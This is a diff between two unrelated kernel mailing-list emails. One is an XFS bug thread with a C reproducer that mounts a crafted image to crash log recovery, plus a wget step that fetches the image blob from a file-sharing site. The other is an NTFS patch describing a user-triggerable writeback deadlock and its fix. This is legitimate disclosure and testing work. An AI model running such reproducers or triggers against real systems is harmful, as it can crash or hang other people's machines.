@@ -1,101 +1,95 @@
-Authentication-Results: smtp.subspace.kernel.org; arc=pass header.oldest-pass=0 smtp.remote-ip=209.85.214.178
-ARC-Seal: i=2; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=pass;
-	t=1798418604;
-	b=f9nB2mWOhRNm1KD6FZ5vSJnDPdYuk/GiH9IkUlmsp3rmq+kwtP+yEkvXehDPmsAJBmZj
-	 X1Jy4cdDQpxuqE6q5ihQW8sKRFYhd0VblSIeYzhSfLmGpMhHR5i+P0fiMB0nl1/ZGoJsk
-	 Y8mcrDx8w67BiJJ/mFQw6S4KnfN/jNKBXmfCYn9n9VdBfNp6ECfm2uj5F7F1FgXlKqwen
-	 9n5NtPrCiRLsXtoKCpQAxfigKhj9qwhELWyd9zc9j59gvkThaE62EIWnsI6obz4yQtrSb
-	 3zw6hctR75HzjM17Kj4DVTtmo1G7wCjmkfbDSeOoPLu+vI9k8ov5tsrynma0s2n3p6g==
-ARC-Message-Signature: i=2; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1798418604;
+Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=74.125.82.175
+ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
+	t=1798419587;
+	b=Cd2Tyw78CIlsEkswvJEeiCKxMl0wTqBg+yhJn7ZXn0+S9UQFy9/sFOcIpreH2aZfwUgL
+	 p4zZVKG3evkpFHwJMQtbL/rk9PLi6SPn7BYU6tuCgI7u73hqfFxJyT0VfdNbAeRl9a39o
+	 yH7mV1KOueSk5CqjxH5V9GchtTM/GsOZ6Mrd9oaDQYsf+A+ed44/drgYQV4IaFIyYFbOP
+	 wkUg964OyTIbziQweKF+ENdEV3TW4jRzyRU+C2pN1XVUx4drhl8Qnu21xVQD4YHxFSHWe
+	 scsfc6iu9lUqPV+B0U7FiYVvCodP7wCXzkHxFZHLaqA4LwTfLPMRd2DiDL2g3bJnCGQ==
+ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
+	a=rsa-sha256; c=relaxed/relaxed; t=1798419587;
 	h=DMARC-Filter:Received:DKIM-Signature:X-Google-DKIM-Signature:
-	 X-Forwarded-Encrypted:X-Gm-Message-State:X-Gm-Gg:X-Received:
-	 MIME-Version:References:In-Reply-To:From:Date:X-Gm-Features:
-	 Message-ID:Subject:To:Cc:Content-Type:Content-Transfer-Encoding;
-	bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
-	b=FT+PWJMq0Hb5iZUApmvZyMZSpebgxvEi1Tkea5gevJbun1iUn6epZL2M7Jr+wPZ8vrOA
-	 Lt3onPqXrKcf9MdQAg/n7tAhniI8do9oj/18xK/NK/PnTMVHqN4X3aocvkrA1Oo2NSABy
-	 1cx01Bq4cHUlkoJ1jINXJJoaZjagAMs06VvnLcpPoLNOMxc0LxC4pnQEJBuNWilZj2huZ
-	 66c+2CkNFvS5h/MRI2kXHNnogK4ZH4+bo0okrdFvmi07GutZ4vok4l82RqNvkjhaxsRrV
-	 wCS8pakKJOrVBK3QC0naQjJu9Y18LWlf8Lw7ZDK3pqquqoqbq06/Fy8v1LTJbMq8QwQ==
-ARC-Authentication-Results: i=2; smtp.subspace.kernel.org; 
-	dmarc=pass header.from=asu.edu;
-	spf=pass smtp.mailfrom=asu.edu;
-	dkim=pass header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=QFZidaHz;
-	arc=pass header.oldest-pass=0 smtp.remote-ip=209.85.214.178
-Received: from mail-pl1-f178.google.com (mail-pl1-f178.google.com [209.85.214.178])
+	 X-Forwarded-Encrypted:X-Gm-Message-State:X-Gm-Gg:X-Received:Received:
+	 From:To:Cc:Subject:Date:Message-ID:X-Mailer:MIME-Version:
+	 Content-Transfer-Encoding;
+	bh=3E5mWGTuVg1mhFKlZvlIEe0Zpm+pLMhvctIl0VCF/T0=;
+	b=1OekRAtftahc7ue2f/gCVqbilAWAzH2S9dmNnbbR2mtONHofSnasFIaDW59ktLHcvQeQ
+	 213FDK3oazRwclwPmnunclirt0hCRhxWUiV0B8jzi5dBxAg+DePYvIKmoMDRISIKCMuQt
+	 bxUEnvvH8ID10i5F+vjnpVM/VjE2Pq5hzGyXuez7Qz3l78LuiAJtCYxGeOWnbNvwcnqQ3
+	 tiYkOO01wI7OiULDj64HUtiYt2Z3sKHSughyAXg+NW/xvqQjJ4XGB3HBCoDiuQgVyQUBM
+	 zYTt0HgQlKnOcuU6DpPg0F8BlPy+kz0wOq5r1svafYiCY9EmBmtGiXoc+kochaQQDFQ==
+ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
+	dmarc=pass header.from=gmail.com;
+	spf=pass smtp.mailfrom=gmail.com;
+	dkim=pass header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=Dcgk2XRI;
+	arc=none smtp.remote-ip=74.125.82.175
+Received: from mail-dy1-f175.google.com (mail-dy1-f175.google.com [74.125.82.175])
 	(using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 085D2606A31F
-	for <linux-kernel@vger.kernel.org>; Mon, 28 Dec 2026 00:43:22 +0000 (UTC)
-DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 085D2606A31F
-Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=asu.edu
-Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=asu.edu
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 00EC5606A32A
+	for <linux-kernel@vger.kernel.org>; Mon, 28 Dec 2026 00:59:46 +0000 (UTC)
+DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 00EC5606A32A
+Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=gmail.com
+Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=gmail.com
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=QFZidaHz
-Received: by mail-pl1-f178.google.com with SMTP id d9443c01a7336-2f74b3a1c2bso32914105ad.1
-        for <linux-kernel@vger.kernel.org>; Sun, 27 Dec 2026 16:43:22 -0800 (PST)
-ARC-Seal: i=1; a=rsa-sha256; t=1798418602; cv=none;
-        d=google.com; s=arc-20260327;
-        b=OCngpKZJX/j+b25vHRk8ONkJdbNOtl4Y/+juQcWDuCCGrm3dWv+CctyKZ1zXWNeH3h
-         V8ahcbCtIh23AWWNPteybWhPp423VZou/1ZnLOutooeSEoofv7/VqT1ha83hg5osUQwf
-         Pp0UEWKlSJ0Z3JESfLmJh8JUVsrETLtfZdTtkEjv7Rn/q7U4x3vJ3cRL2SgvCfbkO6uA
-         KWfT8yhdHbSfDbj44KMdmn7Sn1RIP5onioP5hctQhXwDrgo2JoHg8caw9We8nPvqXNGd
-         wHuJYG3VYTY+g4kgvQ1wcN3QZ09bLqavPhTlFGTV1H41s57Vtz+V6VIrDQkx7e8AhLUm
-         YU9A==
-ARC-Message-Signature: i=1; a=rsa-sha256; c=relaxed/relaxed; d=google.com; s=arc-20260327;
-        h=content-transfer-encoding:cc:to:subject:message-id:date:from
-         :in-reply-to:references:mime-version:dkim-signature;
-        bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
-        fh=9HVJqdlCjE8Iz/3+v3TNP/jerAWDoQUGO4GzpY3f2V4=;
-        b=SIAC87i/N+IjgEX9HBCMCAoS4Y1LoPZCfVdO6gp7AQhRNEE09e0q/tMdDuNkOtldTq
-         0VewfobrTWeW8aeUVgZBoVHUe+oW+uOjn6AJZu3/sGQbj9riD0oVcpCSoIx66Mp1bDtJ
-         tR+7PScwO5C4Ed65nnKx7CTkqSr3Li9v+Doq0H5GQTFMp8Xv/WKvu2ZGfKJzNHokidDg
-         MWBdm2fZECE+1y4rosq0YxVCIikzF5xc5JJLLhCyic/WHbKwPV98YJP4NXiDXYs894el
-         kyxqj2qJxEL695GB0FmINuZL60JSbKbTT+PZmEp60QgwQcF2ARwvC7TfMSrjaTwusU3L
-         iOvg==;
-        darn=vger.kernel.org
-ARC-Authentication-Results: i=1; mx.google.com; arc=none
+	dkim=pass (2048-bit key) header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=Dcgk2XRI
+Received: by mail-dy1-f175.google.com with SMTP id 5a478bee46e88-33fb4680717so8518920eec.1
+        for <linux-kernel@vger.kernel.org>; Sun, 27 Dec 2026 16:59:46 -0800 (PST)
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=asu.edu; s=google; t=1798418602; x=1799023402; darn=vger.kernel.org;
-        h=content-transfer-encoding:content-type:cc:to:subject:message-id
-         :date:from:in-reply-to:references:mime-version:from:to:cc:subject
-         :date:message-id:reply-to:content-type;
-        bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
-        b=QFZidaHzeU/tDsLL3kxRlrYDMIHpmvaoASpBj0F3eDAbAsbQ6Fp4Tx8T14B4wAA+2c
-         awKjOZkk7XXjP3t6q79jAFaCc2bxL1+yi6Ah7JSQyQHAASkopGOBV2r04u0b/Gwx+ZR5
-         2zVdyl1hqap5PhQg0d3IOUkKy+I63isiwUuFWmHbrhXdjhwZ8mdxuduxCMaqmNZNez/9
-         ZfuPwzGUlpbz1VTYHmumOIBZFmFHyrom+TqAaxTvqjq5U3J7AwXCsNUY2V1RcZDCoA0g
-         ryv1Z+cgGnJvIy6afb6hctakaCYvfqesf+lc1zXB/WjZe6KvTx4B0rcEFmcSBGWqH/xP
-         Q/Uw==
+        d=gmail.com; s=20260707; t=1798419586; x=1799024386; darn=vger.kernel.org;
+        h=content-transfer-encoding:mime-version:message-id:date:subject:cc
+         :to:from:from:to:cc:subject:date:message-id:reply-to:content-type;
+        bh=3E5mWGTuVg1mhFKlZvlIEe0Zpm+pLMhvctIl0VCF/T0=;
+        b=Dcgk2XRIRICZCG4+IsHMPaujy+ekHinRGsdiEFFpdGZGLBDOqHRgi6BkZSjVfvIyP3
+         7+RjoO2wl9Tlly7xw/Rh9cJP5stYCd0jHob4XFu4Y2QFraIx/yPXjuR9hWUqflEBBn0Z
+         68Z5Sca2a+jtLIfaP25khsIjXvmHfBCZGxtZD02fV6hUFDZtewhd585oadOo/Xd1OQ1P
+         kasjZRUVMFvnl4OBC8ZdD0qPXXnZpcFu0cZ8ZjBfmLWA3QMx8neTn9wY02D8ASm0PqIo
+         1LQM2W9XgoZkQUXBWpw2Ze1BKke2SRcK3k5GDKFnrXItPmCqCVtaUXIqwmXX47p1d/Ah
+         2jPw==
 X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=1e100.net; s=20260707; t=1798418602; x=1799023402;
-        h=content-transfer-encoding:content-type:cc:to:subject:message-id
-         :date:from:in-reply-to:references:mime-version:x-gm-gg
-         :x-gm-message-state:from:to:cc:subject:date:message-id:reply-to
-         :content-type;
-        bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
-        b=0I6FCYOEp2C/M8ozWt7zEEKdvxhGxZe1z2iNsEaBMwWY5S/tT6gUh9MX4oBpyS6c+P
-         D0BUXhUk4O0F2VYlJfx+BCpOGyKN3LxPJH00Efd7mlG558bpijkdk/edcqN82WNzGyDQ
-         8SlNZODVc7WFUEQyp7wfFUXipXgyYsaU+NqngUAP5xzmVrEFmiJ+qQZToGB0LOsqwiEM
-         ok81/H1nqBrTLvu1VphNMBqldJ72MeV60jr1tJEtyBecuyP1DF8f01976Mu/cCiuKZYd
-         QCyO/av0xNRtvowwzwg9uqxFJ8sS9uSWxw4dOnyu1JJY4sKFIjxXCghM18LlWoZCq5Kx
-         09LA==
-X-Forwarded-Encrypted: i=1; AL+hErGZtYw0+P9vav9yo3gmOXWYSWK7W0QtChmzqyb/VcCmYyp95JbUImQ4lpJSs8MA4zfc/QLW9rw9dNdheZE=@vger.kernel.org
-X-Gm-Message-State: AB4q+uGTVgZz4iayYWb55oqxbQ/CTCaETcuXKYnTcgd3M9OVoZKFVkjw
-	ZJCgY9A+OTl3qi+4TMQ5dAeKbI6SOkBczcHKEBb+IBJe/oLH6livpG3/KGaBisjfISpBlw1Dr0c
-	K1yyRMj1i4selB1ReI5WrN64Ndrmwf3G+VrECs6zQ
-X-Gm-Gg: AZFdTZcZBe8Q/5c1rL55XXmoS5sbcIHxcWdU93h8lOqZQaVUBJ7B4BfpAj8pPz7s3Af
-	m9mnZ+rxSVdCSXs1uf3zHVaZ2N9r5r64+35lwzpd9WU6DoHfR0eyJXn865qcwLt5WkOHZa+Snq9
-	K3deJBcHPcONlOwvqqCvqp0FXHj8vTERnNbsBXoHZjIXtn3UKdYiMFImzie7KcxbmtbvnNVBn2r
-	wooHDqlt+BdEZBpjx64LAKGzqxHBy/VKmdj5HAG7SxFcLGBNaSdS7UBucyndG5HhfzDMBA1r0Gx
-	6mFGlFA3q9OD/5WtFZ2F/kANU/lQjd5RrMiyG+dW4hybVRpZBFXL4Tnp3JRtBrBACuCfgQftw4n
-	0ihiilKP0dnxH1Altt/7HBMQBK89hPHB2wP22Lffh6QdLLlZeEwiSAhNqH5qSKcOBKuAUwMAM8m
-	YB+87+dhlzNnZZ/J6fKuSy9IdAijviWSLYTQ==
-X-Received: by 2002:a17:90b:560d:b0:3bc:c13:ebce with SMTP id
- 98e67ed59e1d1-3bc0c13ed26mr9731021a91.57.1798418602262; Sun, 27 Dec 2026
- 16:43:22 -0800 (PST)
+        d=1e100.net; s=20260707; t=1798419586; x=1799024386;
+        h=content-transfer-encoding:mime-version:message-id:date:subject:cc
+         :to:from:x-gm-gg:x-gm-message-state:from:to:cc:subject:date
+         :message-id:reply-to:content-type;
+        bh=3E5mWGTuVg1mhFKlZvlIEe0Zpm+pLMhvctIl0VCF/T0=;
+        b=caF2KjpMyxlCd22jOZQfUrsRepq2pbkkCcp0sJzfWT20JIn7PUT1gZFsC3nD4OfZhy
+         ySiit/LrPNCHiDa3GlqoCznsgeOKCRNOcGUkrQvkbAtW4aW/NS2XcFSvjpYQvDn51Oi8
+         tmm1Mnqybn5h7PX11Ar3VMWiixa9RWJ7hzzmMQlM7CJyT/aSrCLIcOM5HsmJkXO0s52w
+         hIQbt01MYhUD0KgqLZM2u3yKsXQYpT1jFsGhqw7EvZEWYYN0fR3rSSE38lf2gTW+mVXb
+         BgF8MS1Qi+En0UezkmKBbw1f6NFP6zF9awvSXriOIY4lLJR2lJZWmqJsseA92VVjFf4C
+         ISlw==
+X-Forwarded-Encrypted: i=1; AL+hErEWBEinP9moML+89WPOtrVlv6J2i0hsSDMY7JIMy2MlbFsi7r4HQHtOsMpIoHf8FY2MJ87ubUy3kf2IGIs=@vger.kernel.org
+X-Gm-Message-State: AB4q+uHBU3fMaIsGBeJ8GvYg9S9hOBL8cSjJizszSo4gj6hyMMqCp4k8
+	gDf69O1n2l1vhfytzzeZwYlUPMkjDSTxJx8WaDXB7+wOaqWNgnrDhvcU
+X-Gm-Gg: AZFdTZedBnTlZTxvF6WQSjvYYzh87u6XrwZ+/U30qohxqFIZHPzoOdSE2EzpqsIVr5c
+	f0UqLGZVhVaapDYXtF2k+iBT6zuzoLtjZLkT7oUhjciiOiSnp1VbDuFKwsl5Rm7lLkMcyUlXl0h
+	Nak6oyI7v4V+x3uN1dk6jC3kAV2W83GNr/OSOiKuB4XrJ4+Jl/qZKSybtmedtQpNoesvAxwHuVL
+	Eku5H69a1Oys66kUEFp78qtmT7Z82FaGvvQkkxIUsthpmoGeL3wm4avglrvRc/573N3kp7dCzNa
+	FVkPkASlQtVBT3MRgQ1fQe3icSQto0nJqZ3pkosLBU4XqVPn3OEeBhcQt+FHLMyYxelEQNh0DN7
+	FggT4BV3usZ9JEdPJnuilUKCTY3isL6S/tSgk40EFPcqG2RGWa67sWOy0ZMDS/DrZ+JWW/6Bu5U
+	W3xHNFmXpQ2oJ+nDzLcLYCd9HaY6MrWWQ+o7l5TxucMZipRoCwBPi7owktbYwPG9g11gtNAm+Dn
+	4dSGb8ed/Bvx4FhATBBJf/C8E38rQ26Ajs66ZETKzpdzoY+Wa7wfO63LBcuOCMov9Exwh97wQt3
+	LR5mP9Ws3j7zmjBP1LkM3Y7Uk867apVW+cl01vsGvdBxjEgZf6t8egFF0FRHs7ee1o/UULcHCVi
+	lSuTr1/2hOFm2
+X-Received: by 2002:a05:7300:fb85:b0:38a:c08d:78ea with SMTP id 5a478bee46e88-38b27b00436mr28681826eec.32.1798419585882;
+        Sun, 27 Dec 2026 16:59:45 -0800 (PST)
+Received: from anon-laptop ([2401:4900:8903:521b:2e71:6672:3c24:e06a])
+        by smtp.gmail.com with ESMTPSA id 5a478bee46e88-38d217346eesm37276962eec.2.2026.12.27.16.59.42
+        (version=TLS1_3 cipher=TLS_AES_256_GCM_SHA384 bits=256/256);
+        Sun, 27 Dec 2026 16:59:45 -0800 (PST)
+From: Wahid Khan <wahidzk0091@gmail.com>
+To: linkinjeon@kernel.org
+Cc: hyc.lee@gmail.com,
+	liubaolin12138@163.com,
+	ntfs@lists.linux.dev,
+	linux-kernel@vger.kernel.org,
+	Wahid Khan <wahidzk0091@gmail.com>,
+	stable@vger.kernel.org
+Subject: [PATCH] ntfs: don't pin $DATA attribute inodes in ntfs_writepages()
+Date: Mon, 28 Dec 2026 06:29:39 +0530
+Message-ID: <20261228005939.1991017-1-wahidzk0091@gmail.com>
+X-Mailer: git-send-email 2.56.1
 X-Mailing-List: linux-kernel@vger.kernel.org
 List-Id: <linux-kernel.vger.kernel.org>
 List-Post: <mailto:linux-kernel@vger.kernel.org>
@@ -105,162 +99,74 @@ List-Unsubscribe: <mailto:linux-kernel+unsubscribe@vger.kernel.org>
 List-Owner: <mailto:linux-kernel+owner@vger.kernel.org>
 Precedence: list
 MIME-Version: 1.0
-References: <20260712220854.3131445-1-xmei5@asu.edu> <alSr3bJ8yow3ID9K@infradead.org>
- <CAPpSM+QN-6pgBYLfyYVmBr1b1gXsuOgTci-4V8qwd4wewzf4Mw@mail.gmail.com>
-In-Reply-To: <CAPpSM+QN-6pgBYLfyYVmBr1b1gXsuOgTci-4V8qwd4wewzf4Mw@mail.gmail.com>
-From: Xiang Mei <xmei5@asu.edu>
-Date: Sun, 27 Dec 2026 17:43:11 -0700
-X-Gm-Features: Aa3M54oZjKJ53mCS99pfqF7HKAXGUmIL3fKLucu1ZAHMFuCuE-5stIRkhhyfNSY
-Message-ID: <CAPpSM+RhYHhzpjMb2C2wUAdDRrz7GhZgyj2=gET_y5Txd_fLFg@mail.gmail.com>
-Subject: Re: [PATCH] xfs: reject log continuation for a header-only item in recovery
-To: Christoph Hellwig <hch@infradead.org>
-Cc: Carlos Maiolino <cem@kernel.org>, linux-xfs@vger.kernel.org, linux-kernel@vger.kernel.org, 
-	bestswngs@gmail.com
-Content-Type: text/plain; charset="UTF-8"
-Content-Transfer-Encoding: quoted-printable
+Content-Transfer-Encoding: 8bit
 
-On Tue, Jul 14, 2026 at 6:02=E2=80=AFPM Xiang Mei <xmei5@asu.edu> wrote:
->
-> On Mon, Jul 13, 2026 at 2:12=E2=80=AFAM Christoph Hellwig <hch@infradead.=
-org> wrote:
-> >
-> > On Sun, Jul 12, 2026 at 03:08:54PM -0700, Xiang Mei wrote:
-> > > On an XLOG_WAS_CONT_TRANS op, xlog_recover_add_to_cont_trans() extend=
-s the
-> > > tail item's last region via item->ri_buf[item->ri_cnt-1] without chec=
-king
-> > > that the item has one. A header-only item, created by
-> > > xlog_recover_add_to_trans() when a transaction's first op is a bare
-> > > sizeof(struct xfs_trans_header) op carrying XFS_TRANS_HEADER_MAGIC, s=
-its on
-> > > r_itemq with ri_cnt =3D=3D 0 and ri_buf =3D=3D NULL. A crafted log wh=
-ose ops are
-> > > XLOG_START_TRANS, that header op, then XLOG_WAS_CONT_TRANS thus
-> > > dereferences ((struct kvec *)NULL)[-1] and faults during mount(2) log
-> > > recovery of an untrusted XFS image.
-> > >
-> > > A valid XLOG_WAS_CONT_TRANS only follows a region written with
-> > > XLOG_CONTINUE_TRANS, so ri_cnt >=3D 1 always holds for a real log. Re=
-ject the
-> > > ri_cnt =3D=3D 0 case as corruption with -EFSCORRUPTED, which the call=
-er already
-> > > propagates to abort recovery.
-> >
-> > Looks good:
-> >
-> > Reviewed-by: Christoph Hellwig <hch@lst.de>
-> >
-> > Can you share your code to generate these malformed logs?  Because it
-> > would be really useful  to test these conditions regularly in xfstests.=
-.
-> >
->
-> Of course. Here is some information to reproduce the bug:
->
-> 1. CONFIGS:
-> ```
-> CONFIG_XFS_FS=3Dy
-> CONFIG_BLK_DEV_LOOP=3Dy
-> CONFIG_BLK_DEV_LOOP_MIN_COUNT=3D0
-> CONFIG_TMPFS=3Dy
-> CONFIG_KASAN=3Dy
-> CONFIG_KASAN_INLINE=3Dy
-> ```
->
-> 2. Reproducer (gcc ./exp.c -o ./exploit -lpthread -static -lz -w)
-> ```c
-> #define _GNU_SOURCE
-> #include <stdio.h>
-> #include <stdlib.h>
-> #include <string.h>
-> #include <fcntl.h>
-> #include <unistd.h>
-> #include <errno.h>
-> #include <sys/ioctl.h>
-> #include <sys/mount.h>
-> #include <sys/stat.h>
-> #include <sys/types.h>
-> #include <sys/sysmacros.h>
-> #include <linux/loop.h>
-> #include <zlib.h>
->
-> #include "img_blob.h"
->
-> #define IMG_PATH  "/tmp/poc.img"
-> #define MNT_PATH  "/tmp/mnt"
->
-> static void die(const char *m) { perror(m); exit(1); }
->
-> static void inflate_image(void)
-> {
->     unsigned char *out =3D malloc(IMG_ORIG_SIZE);
->     if (!out) die("malloc");
->
->     z_stream zs;
->     memset(&zs, 0, sizeof(zs));
->     zs.next_in =3D (unsigned char *)img_gz;
->     zs.avail_in =3D img_gz_len;
->     zs.next_out =3D out;
->     zs.avail_out =3D IMG_ORIG_SIZE;
->
->     if (inflateInit2(&zs, 15 + 16) !=3D Z_OK) die("inflateInit2");
->     if (inflate(&zs, Z_FINISH) !=3D Z_STREAM_END) die("inflate");
->     inflateEnd(&zs);
->
->     int fd =3D open(IMG_PATH, O_RDWR | O_CREAT | O_TRUNC, 0644);
->     if (fd < 0) die("open img");
->     if (write(fd, out, zs.total_out) !=3D (ssize_t)zs.total_out) die("wri=
-te img");
->     close(fd);
->     free(out);
-> }
->
-> int main(void)
-> {
->     char loopdev[64];
->
->     inflate_image();
->     mkdir(MNT_PATH, 0755);
->
->     int ctl =3D open("/dev/loop-control", O_RDWR);
->     int devnr =3D ioctl(ctl, LOOP_CTL_GET_FREE);
->     close(ctl);
->     snprintf(loopdev, sizeof(loopdev), "/dev/loop%d", devnr);
->
->     int filefd =3D open(IMG_PATH, O_RDWR);
->     if (filefd < 0) die("open img for loop");
->
->     int loopfd =3D open(loopdev, O_RDWR);
->     if (loopfd < 0) die("open loopdev");
->     if (ioctl(loopfd, LOOP_SET_FD, filefd) < 0) die("LOOP_SET_FD");
->     close(filefd);
->
->     mount(loopdev, MNT_PATH, "xfs", 0, "");
->
->     umount(MNT_PATH);
->     ioctl(loopfd, LOOP_CLR_FD, 0);
->     close(loopfd);
->     return 0;
-> }
->
-> ```
->
-> Please compile after `wget https://filebin.net/68g43o706i6a5qw5/img_blob.=
-h`
-> Please tell me if you need more information to reproduce the bug.
->
-> Xiang
+ntfs_writepages() holds an extra inode reference while it submits bios,
+so that the final iput() of an unlinked inode cannot wait for writeback
+from inside that writeback.
 
-Hi XFS maintainers,
+A named stream inode is unhashed when the stream is removed. If that
+happens while the flusher writes the stream back, the iput() in
+ntfs_writepages() can be the last one. ntfs_drop_big_inode() does not
+keep an unhashed inode under I_SYNC, so it is evicted, and evict() waits
+for the writeback that this worker is running:
 
-Just a gentle follow-up on this patch. I confirmed that the crash is
-still reproducible on the latest XFS upstream, even after Weiming's
-patch landed:
-2094dab19d45 ("xfs: fail recovery on a committed log item with no regions")
-As mentioned earlier, the two patches address different recovery paths
-and are complementary.
+  INFO: task kworker/u16:1:48 blocked for more than 20 seconds.
+  Workqueue: writeback wb_workfn (flush-7:0)
+  Call Trace:
+   inode_wait_for_writeback+0x219/0x320
+   evict+0x2e1/0xa00
+   iput+0x680/0xb20
+   ntfs_writepages+0x2bf/0x350
+   do_writepages+0x234/0x560
+   __writeback_single_inode+0x128/0x1760
+   writeback_sb_inodes+0x6ce/0x18d0
+   wb_writeback+0x224/0x9c0
+   wb_workfn+0x126/0xc80
 
-Thanks for your time and review! I'd be happy to address them and send
-a revised version if needed.
+The flusher never returns and later sync() calls block behind it. An
+unprivileged user with write access to one file can trigger this with the
+default mount options by writing a stream with NTFS_IOC_STREAM_WRITE,
+calling sync() and removing it with NTFS_IOC_STREAM_REMOVE, in a loop.
 
-Xiang
+Don't take the extra reference for $DATA attribute inodes. If the remover
+drops the last reference, evict() now waits in the remover's context and
+the flusher finishes the writeback. Base inodes and index allocation
+inodes keep the reference. A stream inode holds a reference on its base
+inode, so the base inode cannot lose its last one during stream writeback.
+
+Tested on ntfs-next with KASAN and lockdep: the reproducer hangs within a
+minute without the patch and ran three times for 120 seconds with it, and
+once more with a 500 ms delay added after iomap_writepages(). A stress run
+mixing stream removal with create, write and unlink of plain files was
+clean. The hang also reproduces on v7.4.
+
+Fixes: 77dc384207d5 ("ntfs: avoid self-deadlock during inode eviction")
+Cc: stable@vger.kernel.org
+Signed-off-by: Wahid Khan <wahidzk0091@gmail.com>
+---
+ fs/ntfs/aops.c | 7 ++++++-
+ 1 file changed, 6 insertions(+), 1 deletion(-)
+
+diff --git a/fs/ntfs/aops.c b/fs/ntfs/aops.c
+index 9705cf18215..b03d5f647e1 100644
+--- a/fs/ntfs/aops.c
++++ b/fs/ntfs/aops.c
+@@ -283,8 +283,13 @@ static int ntfs_writepages(struct address_space *mapping,
+ 	/*
+ 	 * Prevent eviction in writeback to avoid deadlock in
+ 	 * ntfs_drop_big_inode().
++	 *
++	 * Not for a $DATA attribute inode: it can be unhashed while under
++	 * writeback, and then our iput() would evict it and wait for the
++	 * writeback we are running.
+ 	 */
+-	if ((ni->type == AT_DATA || ni->type == AT_INDEX_ALLOCATION) &&
++	if (((ni->type == AT_DATA && !NInoAttr(ni)) ||
++	     ni->type == AT_INDEX_ALLOCATION) &&
+ 	    igrab(inode))
+ 		need_iput = true;
+ 
+-- 
+2.53.0
+
